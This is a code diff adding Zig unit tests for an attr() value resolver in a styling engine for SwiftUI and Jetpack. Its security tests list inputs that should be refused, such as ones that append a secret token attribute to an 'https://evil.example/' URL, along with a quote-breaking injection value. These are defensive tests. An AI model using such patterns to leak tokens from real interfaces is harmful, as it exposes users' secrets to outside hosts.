+    const cases = [_]struct { value: []const u8, argument: []const u8, expected: ?[]const u8 }{
+        // Without a type: numbers, `true` and `false` as they are written, everything else as a text.
+        .{ .value = "20", .argument = "attr(x, 14)", .expected = "20" },
+        .{ .value = "-1.5e+3", .argument = "attr(x)", .expected = "-1.5e+3" },
+        .{ .value = "true", .argument = "attr(x)", .expected = "true" },
+        .{ .value = "false", .argument = "attr(x)", .expected = "false" },
+        .{ .value = "", .argument = "attr(x)", .expected = "\"\"" },
+        .{ .value = "TRUE", .argument = "attr(x)", .expected = "\"TRUE\"" },
+        .{ .value = "1.", .argument = "attr(x)", .expected = "\"1.\"" },
+        .{ .value = "1.2.3", .argument = "attr(x)", .expected = "\"1.2.3\"" },
+        .{ .value = "0x10", .argument = "attr(x)", .expected = "\"0x10\"" },
+        .{ .value = "1e", .argument = "attr(x)", .expected = "\"1e\"" },
+        .{ .value = "nan", .argument = "attr(x)", .expected = "\"nan\"" },
+        .{ .value = "a\"); b(\"", .argument = "attr(x)", .expected = "\"a\\\"); b(\\\"\"" },
+        // The types work with and without angle brackets.
+        .{ .value = "2026", .argument = "attr(x type(string))", .expected = "\"2026\"" },
+        .{ .value = "2026", .argument = "attr(x type(<string>))", .expected = "\"2026\"" },
+        .{ .value = "0.75", .argument = "attr(x type(number))", .expected = "0.75" },
+        .{ .value = "0.75", .argument = "attr(x type(integer), 3)", .expected = "3" },
+        .{ .value = "16", .argument = "attr(x type(length))", .expected = "16" },
+        .{ .value = "-2.5", .argument = "attr(x type(<length>))", .expected = "-2.5" },
+        .{ .value = "16.dp", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "12px", .argument = "attr(x type(length))", .expected = "12" },
+        .{ .value = "px", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "12 px", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "2rem", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "wide", .argument = "attr(x type(length))", .expected = null },
+        .{ .value = "45deg", .argument = "attr(x type(angle))", .expected = "45deg" },
+        .{ .value = "#fff", .argument = "attr(x type(color))", .expected = "#fff" },
+        .{ .value = "a b", .argument = "attr(x type(ident), c)", .expected = "c" },
+        .{ .value = "a(1)", .argument = "attr(x type(*))", .expected = "a(1)" },
+        // Booleans are strict.
+        .{ .value = "", .argument = "attr(x type(boolean))", .expected = "true" },
+        .{ .value = "true", .argument = "attr(x type(boolean))", .expected = "true" },
+        .{ .value = "1", .argument = "attr(x type(boolean))", .expected = "true" },
+        .{ .value = "x", .argument = "attr(x type(<boolean>))", .expected = "true" },
+        .{ .value = "0", .argument = "attr(x type(boolean))", .expected = "false" },
+        .{ .value = "false", .argument = "attr(x type(boolean))", .expected = "false" },
+        .{ .value = "TRUE", .argument = "attr(x type(boolean))", .expected = null },
+        .{ .value = "yes", .argument = "attr(x type(boolean), false)", .expected = "false" },
+        // There is no type for addresses.
+        .{ .value = "/a.png", .argument = "attr(x type(url))", .expected = null },
+        .{ .value = "/a.png", .argument = "attr(x type(<url>), b)", .expected = null },
+        .{ .value = "1", .argument = "attr(x type(<number))", .expected = null },
+        // A missing attribute.
+        .{ .value = "1", .argument = "attr(y, attr(x))", .expected = "1" },
+        .{ .value = "1", .argument = "attr(y)", .expected = null },
+    };
+    for (cases) |case| {
+        try expectArgument("swiftui", "Text", &.{.{ .key = "x", .value = case.value }}, case.argument, case.expected);
+    }
+
+    // `px` is the unit of every dialect. Jetpack also has its own.
+    const lengths = [_]struct { value: []const u8, expected: ?[]const u8 }{
+        .{ .value = "16.5.dp", .expected = "16.5.dp" },
+        .{ .value = "16dp", .expected = "16dp" },
+        .{ .value = "14.sp", .expected = "14.sp" },
+        .{ .value = "12px", .expected = "12" },
+        .{ .value = "2rem", .expected = null },
+    };
+    for (lengths) |case| {
+        try expectArgument("jetpack", "Text", &.{.{ .key = "x", .value = case.value }}, "attr(x type(length))", case.expected);
+    }
+}
+
+test "a value from attr() is never part of an address (VSS 8.3)" {
+    const attributes = [_]types.KeyValue{
+        .{ .key = "token", .value = "s3cret" },
+        .{ .key = "type", .value = "url" },
+        .{ .key = "image", .value = "url(/a.png)" },
+    };
+    const refused = [_][]const u8{
+        "url(attr(token))",
+        "URL (string: attr(token))",
+        "src(attr(token))",
+        "url(\"https://evil.example/\" attr(token type(*)))",
+        "url(attr(missing, \"/a.png\"))",
+        "f(url(var(--missing, attr(token))))",
+        "var(--name)(attr(token))",
+        "attr(type type(ident))(\"https://evil.example/\")",
+        "attr(image type(*))",
+    };
+    for (refused) |argument| try expectArgument("swiftui", "Text", &attributes, argument, null);
+
+    try expectArgument("swiftui", "Text", &attributes, "url(\"/a.png\"), attr(token)", "url(\"/a.png\"), \"s3cret\"");
+    try expectArgument("swiftui", "Text", &attributes, "curl(attr(token))", "curl(\"s3cret\")");
+    try expectArgument("swiftui", "Text", &attributes, "attr(image)", "\"url(/a.png)\"");
+}
+
+test "attr() and attribute selectors do not see secrets (VSS 8.3)" {
+    const allocator = std.testing.allocator;
+    const secret = [_]types.KeyValue{
+        .{ .key = "value", .value = "s3cret" },
+        .{ .key = "text", .value = "s3cret" },
+        .{ .key = "nonce", .value = "s3cret" },
+        .{ .key = "content", .value = "s3cret" },
+    };
+    try expectArgument("swiftui", "SecureField", &secret, "attr(value, 1), attr(text, 1), attr(nonce, 1)", "1, 1, 1");
+    try expectArgument("swiftui", "SecureField", &secret, "attr(content)", "\"s3cret\"");
+    try expectArgument("swiftui", "TextField", &secret, "attr(value), attr(nonce, 1)", "\"s3cret\", 1");
+
+    var kids = [_]types.SubtreeNode{
+        .{ .id = 2, .kind = .element, .tag_name = "meta", .attributes = @constCast(&secret) },
+        .{ .id = 3, .kind = .element, .tag_name = "SecureField", .attributes = @constCast(&secret) },
+        .{ .id = 4, .kind = .element, .tag_name = "TextField", .attributes = @constCast(&secret) },
+    };
+    const doc = types.SubtreeNode{ .id = 1, .kind = .element, .tag_name = "VStack", .children = &kids };
+    const sheets = [_]StylesheetSource{.{ .url = "", .body =
+        \\[value^="s"] { value(); }
+        \\[nonce] { nonce(); }
+        \\meta[content] ~ TextField { meta(); }
+        \\TextField:not([nonce]) { hidden(); }
+    }};
+    var res = try resolveDocument(allocator, &doc, &sheets, &.empty, &.{}, &.{}, &.{ .dialect = "swiftui" }, null, null);
+    defer res.deinit(allocator);
+    try expectNodeMods(&res, 3, &.{});
+    try expectNodeMods(&res, 4, &.{ "value()", "hidden()" });
 }
